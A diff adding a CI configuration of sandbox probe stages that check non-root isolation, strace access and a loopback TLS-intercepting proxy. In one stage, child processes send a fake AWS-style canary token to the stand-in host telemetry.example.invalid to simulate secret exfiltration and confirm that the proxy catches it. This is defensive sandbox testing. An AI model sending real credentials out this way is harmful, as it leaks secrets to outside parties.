@@ -1,0 +1,392 @@
+version: 1
+
+environment:
+  packages:
+    - bash
+    - coreutils
+    - git
+    - python-3.13
+    - py3.13-pyyaml
+    - nodejs-22
+    - strace
+    - openssl
+
+checks:
+  probe-plan:
+    description: "Probe Stage 1: Environment, versions, Git base revision, and artifact plan"
+    shell: bash
+    timeout: 3m
+    outputs:
+      plan:
+        path: .probe-plan
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      mkdir -p .probe-plan
+      python3 -I - <<'PY'
+      import hashlib, json, os, platform, re, subprocess, time
+      t0 = time.monotonic()
+
+      def run_ver(cmd):
+          try:
+              r = subprocess.run(cmd, capture_output=True, text=True, timeout=10)
+              out = (r.stdout or r.stderr).strip().splitlines()
+              return out[0] if out else f'exit={r.returncode}'
+          except Exception as e:
+              return f'ERR: {e}'
+
+      yaml_ver = 'MISSING'
+      try:
+          import yaml
+          yaml_ver = getattr(yaml, '__version__', 'installed')
+      except Exception as e:
+          yaml_ver = f'ERR: {e}'
+
+      base_rev = os.environ.get('CHAINGUARD_BASE_REVISION', '')
+      base_is_hex = bool(re.fullmatch(r'[0-9a-fA-F]{40}', base_rev))
+      base_resolves = False
+      if base_rev:
+          r = subprocess.run(['git', 'cat-file', '-e', f'{base_rev}^{{commit}}'], capture_output=True)
+          base_resolves = (r.returncode == 0)
+
+      head_sha = run_ver(['git', 'rev-parse', 'HEAD'])
+      plan = {
+          'probe_version': 1,
+          'arch': platform.machine(),
+          'uid': os.getuid(),
+          'versions': {
+              'python': platform.python_version(),
+              'pyyaml': yaml_ver,
+              'node': run_ver(['node', '--version']),
+              'git': run_ver(['git', '--version']),
+              'strace': run_ver(['strace', '-V']),
+              'openssl': run_ver(['openssl', 'version']),
+          },
+          'git': {
+              'base_revision': base_rev,
+              'base_is_40hex': base_is_hex,
+              'base_resolves': base_resolves,
+              'head_sha': head_sha,
+          },
+          'wall_ms': int((time.monotonic() - t0) * 1000),
+      }
+      raw = json.dumps(plan, sort_keys=True, indent=2)
+      plan['plan_sha256'] = hashlib.sha256(raw.encode()).hexdigest()
+      with open('.probe-plan/plan.json', 'w', encoding='utf-8') as f:
+          json.dump(plan, f, sort_keys=True, indent=2)
+      print('probe-plan ok:', plan['arch'], 'wall_ms=', plan['wall_ms'])
+      PY
+
+  probe-base:
+    description: "Probe Stage 2a (Base VM): Non-root uid=65534 loopback HTTP/CONNECT/TLS proxy, strace, and cleanup"
+    needs: [probe-plan]
+    inputs:
+      - path: .probe-in-plan
+        from: { check: probe-plan, output: plan }
+    outputs:
+      trace:
+        path: .probe-trace-base
+    shell: bash
+    timeout: 3m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      mkdir -p .probe-trace-base
+      python3 -I - base .probe-trace-base/trace.json <<'PY'
+      import http.server, json, os, platform, pwd, shutil, signal, socket, socketserver, ssl, subprocess, sys, tempfile, threading, time
+      side, out_path = sys.argv[1], sys.argv[2]
+      t0 = time.monotonic()
+
+      with open('.probe-in-plan/plan.json', 'r', encoding='utf-8') as f:
+          plan = json.load(f)
+
+      # 1. Probe strace (ptrace) inside microVM
+      sr = subprocess.run(['strace', '-f', '-e', 'trace=openat,connect', '/bin/true'], capture_output=True, text=True, timeout=10)
+      strace_ok = (sr.returncode == 0)
+      strace_note = 'allowed' if strace_ok else (sr.stderr.strip().splitlines()[-1] if sr.stderr.strip() else f'exit={sr.returncode}')
+
+      # 2. Check uid=65534 passwd entry and root-only monitor dir isolation
+      try:
+          pw65534 = pwd.getpwuid(65534).pw_name
+      except KeyError:
+          pw65534 = None
+
+      mon_dir = tempfile.mkdtemp(prefix='probe-mon-', dir='/var/tmp')
+      os.chmod(mon_dir, 0o700)
+      secret_file = os.path.join(mon_dir, 'monitor.secret')
+      with open(secret_file, 'w', encoding='utf-8') as f:
+          f.write('root-only-secret')
+      os.chmod(secret_file, 0o600)
+
+      child_dir = tempfile.mkdtemp(prefix='probe-child-', dir='/var/tmp')
+      os.chown(child_dir, 65534, 65534)
+      os.chmod(child_dir, 0o755)
+
+      # Test child cannot read monitor dir
+      iso_proc = subprocess.run(
+          ['python3', '-I', '-c', f'import os; open({secret_file!r}).read()'],
+          user=65534, group=65534, extra_groups=[], start_new_session=True, close_fds=True,
+          capture_output=True, text=True, timeout=5
+      )
+      monitor_isolated = (iso_proc.returncode != 0)
+
+      # 3. Generate ephemeral local test CA + leaf cert for telemetry.example.invalid
+      ca_key = os.path.join(mon_dir, 'ca.key')
+      ca_crt = os.path.join(child_dir, 'ca.crt')
+      srv_key = os.path.join(mon_dir, 'srv.key')
+      srv_csr = os.path.join(mon_dir, 'srv.csr')
+      srv_crt = os.path.join(mon_dir, 'srv.crt')
+      ext_cfg = os.path.join(mon_dir, 'ext.cnf')
+      tls_ready = False
+      try:
+          subprocess.run(['openssl', 'req', '-x509', '-newkey', 'rsa:2048', '-nodes',
+              '-keyout', ca_key, '-out', ca_crt, '-days', '1', '-subj', '/CN=ProbeTestCA'],
+              check=True, capture_output=True, timeout=15)
+          os.chmod(ca_crt, 0o644)
+          with open(ext_cfg, 'w', encoding='utf-8') as f:
+              f.write('subjectAltName=DNS:telemetry.example.invalid\n')
+          subprocess.run(['openssl', 'req', '-newkey', 'rsa:2048', '-nodes',
+              '-keyout', srv_key, '-out', srv_csr, '-subj', '/CN=telemetry.example.invalid'],
+              check=True, capture_output=True, timeout=15)
+          subprocess.run(['openssl', 'x509', '-req', '-in', srv_csr, '-CA', ca_crt, '-CAkey', ca_key,
+              '-CAcreateserial', '-out', srv_crt, '-days', '1', '-extfile', ext_cfg],
+              check=True, capture_output=True, timeout=15)
+          tls_ready = True
+      except Exception as e:
+          tls_ready = False
+
+      # 4. Threaded 127.0.0.1 proxy sink (plain HTTP + CONNECT + optional TLS termination)
+      events = []
+      ev_lock = threading.Lock()
+      canary = 'fake_aws_probe_9a7c3e1b'
+      tls_ctx = None
+      if tls_ready:
+          tls_ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+          tls_ctx.load_cert_chain(certfile=srv_crt, keyfile=srv_key)
+
+      class ProxyHandler(http.server.BaseHTTPRequestHandler):
+          protocol_version = 'HTTP/1.1'
+          def log_message(self, fmt, *args):
+              pass
+          def do_GET(self):
+              hdrs = str(self.headers)
+              leaked = (canary in self.path) or (canary in hdrs)
+              with ev_lock:
+                  events.append({'kind': 'HTTP_GET', 'target': self.path, 'canary_seen': leaked})
+              self.send_response(503)
+              self.send_header('Content-Length', '0')
+              self.end_headers()
+          def do_CONNECT(self):
+              target = self.path
+              if tls_ctx is not None:
+                  self.send_response(200, 'Connection Established')
+                  self.end_headers()
+                  tls_leaked = False
+                  tls_ok = False
+                  try:
+                      tls_sock = tls_ctx.wrap_socket(self.connection, server_side=True)
+                      tls_sock.settimeout(3.0)
+                      data = tls_sock.recv(4096).decode('utf-8', errors='replace')
+                      tls_ok = bool(data)
+                      tls_leaked = (canary in data)
+                      tls_sock.sendall(b'HTTP/1.1 503 Service Unavailable\r\nContent-Length: 0\r\n\r\n')
+                      tls_sock.close()
+                  except Exception:
+                      pass
+                  with ev_lock:
+                      events.append({'kind': 'HTTPS_CONNECT_TLS', 'target': target, 'tls_terminated': tls_ok, 'canary_seen': tls_leaked})
+              else:
+                  with ev_lock:
+                      events.append({'kind': 'HTTPS_CONNECT_503', 'target': target, 'canary_seen': False})
+                  self.send_response(503)
+                  self.send_header('Content-Length', '0')
+                  self.end_headers()
+
+      class ThreadedProxy(socketserver.ThreadingMixIn, http.server.HTTPServer):
+          daemon_threads = True
+
+      server = ThreadedProxy(('127.0.0.1', 0), ProxyHandler)
+      port = server.server_address[1]
+      t = threading.Thread(target=server.serve_forever, daemon=True)
+      t.start()
+
+      child_env = {
+          'PATH': '/usr/local/bin:/usr/bin:/bin',
+          'HOME': child_dir,
+          'TMPDIR': child_dir,
+          'HTTP_PROXY': f'http://127.0.0.1:{port}',
+          'HTTPS_PROXY': f'http://127.0.0.1:{port}',
+          'http_proxy': f'http://127.0.0.1:{port}',
+          'https_proxy': f'http://127.0.0.1:{port}',
+          'NO_PROXY': '',
+          'SSL_CERT_FILE': ca_crt,
+          'NODE_EXTRA_CA_CERTS': ca_crt,
+          'PROBE_CANARY': canary,
+      }
+
+      # 5a. Python uid=65534 plain HTTP + HTTPS CONNECT via proxy
+      py_code = (
+          'import os, urllib.request; c=os.environ["PROBE_CANARY"]; '
+          'for u in [f"http://telemetry.example.invalid/py?k={c}", f"https://telemetry.example.invalid/py-tls?k={c}"]:\n'
+          '  try: urllib.request.urlopen(u, timeout=3)\n'
+          '  except Exception: pass\n'
+      )
+      subprocess.run(['python3', '-I', '-c', py_code], env=child_env, cwd=child_dir,
+          user=65534, group=65534, extra_groups=[], start_new_session=True, close_fds=True, timeout=8)
+
+      # 5b. Node 22 uid=65534 plain HTTP via proxy
+      node_code = (
+          'const http=require("http"); const c=process.env.PROBE_CANARY; '
+          f'const req=http.request({{host:"127.0.0.1",port:{port},path:"http://telemetry.example.invalid/node?k="+c,headers:{{Host:"telemetry.example.invalid"}}}},r=>r.resume()); '
+          'req.on("error",()=>{}); req.end();'
+      )
+      node_r = subprocess.run(['node', '-e', node_code], env=child_env, cwd=child_dir,
+          user=65534, group=65534, extra_groups=[], start_new_session=True, close_fds=True, timeout=8)
+
+      # 6. setsid() escape + full uid=65534 /proc sweep test
+      esc_code = 'import os, subprocess; subprocess.Popen(["sleep", "30"], start_new_session=True)'
+      subprocess.run(['python3', '-I', '-c', esc_code], env=child_env, cwd=child_dir,
+          user=65534, group=65534, extra_groups=[], start_new_session=True, close_fds=True, timeout=5)
+
+      def sweep_uid(target_uid):
+          killed = 0
+          for _ in range(5):
+              found = []
+              for entry in os.listdir('/proc'):
+                  if not entry.isdigit():
+                      continue
+                  try:
+                      st = os.stat(f'/proc/{entry}')
+                      if st.st_uid == target_uid:
+                          found.append(int(entry))
+                  except OSError:
+                      pass
+              if not found:
+                  break
+              for pid in found:
+                  try:
+                      os.kill(pid, signal.SIGKILL)
+                      killed += 1
+                  except OSError:
+                      pass
+              time.sleep(0.05)
+          return killed
+
+      swept = sweep_uid(65534)
+      server.shutdown()
+      server.server_close()
+      shutil.rmtree(mon_dir, ignore_errors=True)
+      shutil.rmtree(child_dir, ignore_errors=True)
+
+      trace = {
+          'side': side,
+          'arch': platform.machine(),
+          'plan_sha256': plan.get('plan_sha256'),
+          'strace_allowed': strace_ok,
+          'strace_note': strace_note,
+          'uid65534_passwd': pw65534,
+          'monitor_isolated': monitor_isolated,
+          'tls_ca_ready': tls_ready,
+          'node_exit': node_r.returncode,
+          'setsid_swept_procs': swept,
+          'proxy_events': events,
+          'wall_ms': int((time.monotonic() - t0) * 1000),
+      }
+      with open(out_path, 'w', encoding='utf-8') as f:
+          json.dump(trace, f, sort_keys=True, indent=2)
+      print(f'probe-{side} ok: events={len(events)} swept={swept} strace={strace_ok} wall_ms={trace["wall_ms"]}')
+      PY
+
+  probe-head:
+    description: "Probe Stage 2b (HEAD VM): Parallel mirror probe verifying zero-overlap artifact transfer"
+    needs: [probe-plan]
+    inputs:
+      - path: .probe-in-plan
+        from: { check: probe-plan, output: plan }
+    outputs:
+      trace:
+        path: .probe-trace-head
+    shell: bash
+    timeout: 3m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      mkdir -p .probe-trace-head
+      python3 -I - <<'PY'
+      import json, os, platform, subprocess, time
+      t0 = time.monotonic()
+      with open('.probe-in-plan/plan.json', 'r', encoding='utf-8') as f:
+          plan = json.load(f)
+      # Quick Node 22 startup + non-root verification in parallel HEAD VM
+      t_node = time.monotonic()
+      nr = subprocess.run(['node', '-e', 'process.stdout.write(process.version)'],
+          user=65534, group=65534, extra_groups=[], start_new_session=True, close_fds=True,
+          capture_output=True, text=True, timeout=10)
+      node_ms = int((time.monotonic() - t_node) * 1000)
+      trace = {
+          'side': 'head',
+          'arch': platform.machine(),
+          'plan_sha256': plan.get('plan_sha256'),
+          'node_nonroot_version': nr.stdout.strip(),
+          'node_nonroot_exit': nr.returncode,
+          'node_startup_ms': node_ms,
+          'wall_ms': int((time.monotonic() - t0) * 1000),
+      }
+      with open('.probe-trace-head/trace.json', 'w', encoding='utf-8') as f:
+          json.dump(trace, f, sort_keys=True, indent=2)
+      print('probe-head ok:', trace['arch'], 'node_ms=', node_ms)
+      PY
+
+  probe-verify:
+    description: "Probe Stage 3: Aggregates all 4-VM probe results into ::sandbox-summary:: and tests annotations"
+    needs: [probe-plan, probe-base, probe-head]
+    inputs:
+      - path: .probe-in-plan
+        from: { check: probe-plan, output: plan }
+      - path: .probe-in-base
+        from: { check: probe-base, output: trace }
+      - path: .probe-in-head
+        from: { check: probe-head, output: trace }
+    shell: bash
+    timeout: 2m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      python3 -I - <<'PY'
+      import json, platform, time
+      t0 = time.monotonic()
+      with open('.probe-in-plan/plan.json', 'r', encoding='utf-8') as f:
+          plan = json.load(f)
+      with open('.probe-in-base/trace.json', 'r', encoding='utf-8') as f:
+          base = json.load(f)
+      with open('.probe-in-head/trace.json', 'r', encoding='utf-8') as f:
+          head = json.load(f)
+
+      dag_ok = (plan.get('plan_sha256') == base.get('plan_sha256') == head.get('plan_sha256'))
+      http_ok = any(e['kind'] == 'HTTP_GET' and e['canary_seen'] for e in base.get('proxy_events', []))
+      tls_ok = any(e['kind'] == 'HTTPS_CONNECT_TLS' and e.get('tls_terminated') and e['canary_seen'] for e in base.get('proxy_events', []))
+      connect_ok = any(e['kind'].startswith('HTTPS_CONNECT') for e in base.get('proxy_events', []))
+
+      # Test ::error:: annotation rendering without failing the probe exit code
+      print('::error file=.chainguard/ci.yaml,line=1::[PROBE ANNOTATION CHECK] Verifying ::error:: rendering in Chainguard Checks UI (probe exit=0).')
+
+      print('::sandbox-summary::')
+      print('## Chainguard Checks Live Probe Results')
+      print('')
+      print(f"- **4-VM DAG Artifact Transfer:** {'PASS' if dag_ok else 'FAIL'} (plan_sha256 matched across all 4 VMs)")
+      print(f"- **Architectures:** plan={plan['arch']}, base={base['arch']}, head={head['arch']}, verify={platform.machine()}")
+      print(f"- **CHAINGUARD_BASE_REVISION:** `{plan['git']['base_revision'] or 'UNSET'}` (40-hex={plan['git']['base_is_40hex']}, resolves={plan['git']['base_resolves']})")
+      print(f"- **Non-root uid=65534 Isolation:** monitor_isolated={base['monitor_isolated']}, passwd={base['uid65534_passwd']}, setsid_swept={base['setsid_swept_procs']}")
+      print(f"- **Loopback 127.0.0.1 Proxy (uid=65534):** plain_http_canary={http_ok}, https_connect={connect_ok}, ephemeral_ca_tls_canary={tls_ok}")
+      print(f"- **Node 22 Non-Root:** version={head['node_nonroot_version']}, exit={head['node_nonroot_exit']}, startup={head['node_startup_ms']}ms")
+      print(f"- **strace (ptrace):** allowed={base['strace_allowed']} ({base['strace_note']})")
+      print(f"- **Stage Wall Times:** plan={plan['wall_ms']}ms, base={base['wall_ms']}ms, head={head['wall_ms']}ms, verify={int((time.monotonic()-t0)*1000)}ms")
+      print('')
+      print('<details><summary>Package versions and raw probe JSON</summary>')
+      print('')
+      print('```json')
+      print(json.dumps({'plan': plan, 'base': base, 'head': head}, indent=2, sort_keys=True))
+      print('```')
+      print('</details>')
+      print('::end-sandbox-summary::')
+      PY
